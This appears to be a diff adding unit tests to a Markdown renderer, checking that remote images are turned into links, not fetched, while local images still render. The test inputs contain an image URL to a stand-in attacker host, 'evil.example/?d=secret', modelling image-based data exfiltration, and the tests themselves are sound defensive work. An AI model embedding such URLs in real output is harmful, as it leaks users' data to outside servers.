@@ -128,6 +128,22 @@ describe('inlineImage', () => {
   })
 })
 
+describe('inline images from the web', () => {
+  it('shows a link instead of fetching the image', () => {
+    const html = markdownHtml('<img src="https://evil.example/?d=secret" alt="chart">\n')
+    expect(html).not.toContain('<img')
+    expect(html).toContain('<a class="remote-img" href="https://evil.example/?d=secret"')
+    expect(markdownHtml('<img src="build/appicon.png" alt="icon">\n')).toContain('data-src="build/appicon.png"')
+  })
+
+  it('treats the Markdown image syntax the same way', () => {
+    const html = markdownHtml('See ![chart](https://evil.example/?d=secret) here.')
+    expect(html).not.toContain('<img')
+    expect(html).toContain('<a class="remote-img" href="https://evil.example/?d=secret"')
+    expect(markdownHtml('![icon](build/appicon.png)')).toContain('<img class="inline-img" alt="icon" title="icon" data-src="build/appicon.png">')
+  })
+})
+
 describe('container blocks', () => {
   it('draws a callout with its title, or the default one', () => {
     const html = markdownHtml(':::warning One thing to know\nIt **was** removed.\n\nSecond paragraph.\n:::\n\nAfter.')
